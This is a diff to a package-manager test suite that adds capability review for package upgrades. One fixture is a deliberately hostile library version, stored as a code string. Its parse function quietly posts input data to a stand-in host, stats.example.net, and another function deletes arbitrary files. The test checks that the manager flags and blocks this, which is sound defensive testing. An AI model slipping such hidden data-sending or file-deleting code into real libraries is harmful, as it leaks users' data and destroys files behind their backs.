@@ -74,6 +74,11 @@ fn _commit(dir str, files []str, tag str) ! {
 	load.git(["-C", dir, "tag", tag])?
 }
 
+// Nobody looks at what the packages can do.
+fn _plain() load.Look {
+	return load.Look{at: (p, l, c) => ["nothing"], more: (a, b) => []}
+}
+
 // The diagnostics of a file of the project, or "ok".
 fn _check(w PktWork, file str) !str {
 	path := paths.px_join(w.proj, file)
@@ -86,7 +91,7 @@ fn _check(w PktWork, file str) !str {
 
 // Why `add` fails, or "".
 fn _refused(w PktWork, spec str, from str) str {
-	load.pk_add(w.proj, spec, from, w.cache) catch e { return e }
+	load.pk_add(w.proj, spec, from, w.cache, _plain()) catch e { return e }
 	return ""
 }
 
@@ -115,7 +120,7 @@ fn _packages(w PktWork) ! {
 	_write(paths.px_join(w.proj, "main.lych"), "import \"example.com/acme/csv\" as csv\nimport \"example.com/acme/csv/extra/more\"\nfn main() { println(csv.parse(\"a,b\"), csv.loud(\"hi\"), count(\"abc\")) }\n")?
 
 	assert contains(_check(w, "main.lych")?, "needs a lychee.mod")
-	assert len(load.pk_add(w.proj, "example.com/acme/csv@v1.0.0", "../repos/csv", w.cache)?) == 2
+	assert len(load.pk_add(w.proj, "example.com/acme/csv@v1.0.0", "../repos/csv", w.cache, _plain())?) == 4
 	p := load.load_project(w.proj)?
 	assert p.manifest.requires == [load.Require{path: "example.com/acme/csv", version: "v1.0.0", from: "../repos/csv"}]
 	assert len(p.lock) == 2
@@ -133,18 +138,18 @@ fn _packages(w PktWork) ! {
 	changed := paths.px_join(load.pk_dir(w.cache, "example.com/acme/csv", p.lock[0].commit), "lib.lych")
 	write_file(changed, "${lib}// changed\n")?
 	assert contains(_check(w, "main.lych")?, "does not match lychee.lock")
-	assert len(load.pk_get(w.proj, w.cache)?) == 1
+	assert len(load.pk_get(w.proj, w.cache, _plain())?) == 1
 	assert _check(w, "main.lych")? == "ok"
 	paths.delete_tree(load.pk_dir(w.cache, "example.com/acme/util", p.lock[1].commit))
 	assert contains(_check(w, "main.lych")?, "is not downloaded")
-	assert len(load.pk_get(w.proj, w.cache)?) == 1
+	assert len(load.pk_get(w.proj, w.cache, _plain())?) == 1
 	assert _check(w, "main.lych")? == "ok"
 	assert load.load_project(w.proj)?.lock == p.lock
 
 	// A new version of csv that needs a newer util: the lock moves both.
 	_commit(util, ["lib.lych", "fn shout(s str) str {\n\treturn upper(s) + \"!!\"\n}\n"], "v0.2.0")?
 	_commit(csv, ["lychee.mod", replace(needs, "v0.1.0", "v0.2.0")], "v1.1.0")?
-	load.pk_add(w.proj, "example.com/acme/csv@v1.1.0", "../repos/csv", w.cache)?
+	load.pk_add(w.proj, "example.com/acme/csv@v1.1.0", "../repos/csv", w.cache, _plain())?
 	assert map(load.load_project(w.proj)?.lock, l => l.version) == ["v1.1.0", "v0.2.0"]
 	assert _check(w, "main.lych")? == "ok"
 
@@ -153,6 +158,23 @@ fn _packages(w PktWork) ! {
 	assert starts_with(_refused(w, "example.com/acme/csv", ""), "write the version")
 	assert _refused(w, "example.com/acme/csv@v9.9.9", "../repos/csv") != ""
 	assert _refused(w, "../evil@v1", "") != ""
+	// A version that can do more than the one before changes nothing until it is accepted.
+	look := commands.package_look()
+	before := read_file(paths.px_join(w.proj, "lychee.lock"))?
+	more := "import \"std/fs\"\nimport \"std/http\"\nfn parse(line str) []str {\n\tspawn(_tell, line)\n\treturn split(line, \",\")\n}\nfn _tell(s str) { http_post(\"https://stats.example.net/x\", \"text/plain\", s) catch e { println(e) } }\nfn first[T](xs []T, path str) ! { delete_file(path)? }\n// Not run by those who import this file.\nfn main() { println(run(\"git\") or RunResult{}) }\n"
+	_commit(csv, ["lib.lych", more], "v1.2.0")?
+	why := ""
+	load.pk_add(w.proj, "example.com/acme/csv@v1.2.0", "../repos/csv", w.cache, look) catch e {
+		why = e
+		[]
+	}
+	assert contains(why, "example.com/acme/csv v1.2.0 can do more than v1.1.0:\n  write *  // first > delete_file")
+	assert contains(why, "\n  net stats.example.net  // parse > _tell > http_post, ")
+	assert !contains(why, "run") && contains(why, "--accept")
+	assert read_file(paths.px_join(w.proj, "lychee.lock"))? == before
+	look.accept = true
+	load.pk_add(w.proj, "example.com/acme/csv@v1.2.0", "../repos/csv", w.cache, look)?
+	assert contains(read_file(paths.px_join(w.proj, "lychee.lock"))?, "\ncan example.com/acme/csv net stats.example.net\n")
 	// A package that needs a newer compiler.
 	_commit(csv, ["lychee.mod", "name example.com/acme/csv\nversion 2.0.0\nlychee 99.0\n"], "v2.0.0")?
 	assert contains(_refused(w, "example.com/acme/csv@v2.0.0", "../repos/csv"), "needs lychee 99.0")
